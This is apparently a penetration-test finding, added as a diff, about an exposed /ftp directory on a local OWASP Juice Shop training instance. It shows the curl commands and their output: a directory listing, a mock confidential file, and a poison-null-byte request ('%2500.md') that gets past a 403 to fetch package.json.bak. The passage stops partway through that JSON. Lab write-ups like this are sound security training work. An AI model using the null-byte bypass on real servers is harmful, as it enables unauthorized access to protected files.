@@ -1,0 +1,53 @@
+# F-004 /ftp exposed — 2026-12-04T19:55:57+07:00
+$ curl -s http://127.0.0.1:3001/ftp   (directory listing, nama file diekstrak)
+quarantine
+acquisitions.md
+announcement_encrypted.md
+coupons_2013.md.bak
+eastere.gg
+encrypt.pyc
+incident-support.kdbx
+legal.md
+package-lock.json.bak
+package.json.bak
+suspicious_errors.yml
+
+$ curl -s http://127.0.0.1:3001/ftp/acquisitions.md
+# Planned Acquisitions
+
+> This document is confidential! Do not distribute!
+
+Our company plans to acquire several competitors within the next year.
+This will have a significant stock market impact as we will elaborate in
+detail in the following paragraph:
+
+Lorem ipsum dolor sit amet, consetetur sadipscing elitr, sed diam nonumy
+eirmod tempor invidunt ut labore et dolore magna aliquyam erat, sed diam
+voluptua. At vero eos et accusam et justo duo dolores et ea rebum. Stet
+clita kasd gubergren, no sea takimata sanctus est Lorem ipsum dolor sit
+amet. Lorem ipsum dolor sit amet, consetetur sadipscing elitr, sed diam
+nonumy eirmod tempor invidunt ut labore et dolore magna aliquyam erat,
+sed diam voluptua. At vero eos et accusam et justo duo dolores et ea
+rebum. Stet clita kasd gubergren, no sea takimata sanctus est Lorem
+ipsum dolor sit amet.
+
+Our shareholders will be excited. It's true. No fake news.
+
+$ curl -s -o /dev/null -w '%{http_code}' http://127.0.0.1:3001/ftp/package.json.bak  (tanpa bypass)
+403
+$ curl -s http://127.0.0.1:3001/ftp/package.json.bak%2500.md  (poison null byte)
+{
+  "name": "juice-shop",
+  "version": "6.2.0-SNAPSHOT",
+  "description": "An intentionally insecure JavaScript Web Application",
+  "homepage": "http://owasp-juice.shop",
+  "author": "Björn Kimminich <bjoern.kimminich@owasp.org> (https://kimminich.de)",
+  "contributors": [
+    "Björn Kimminich",
+    "Jannik Hollenbach",
+    "Aashish683",
+    "greenkeeper[bot]",
+    "MarcRler",
+    "agrawalarpit14",
+    "Scar26",
+    "CaptainFreak",
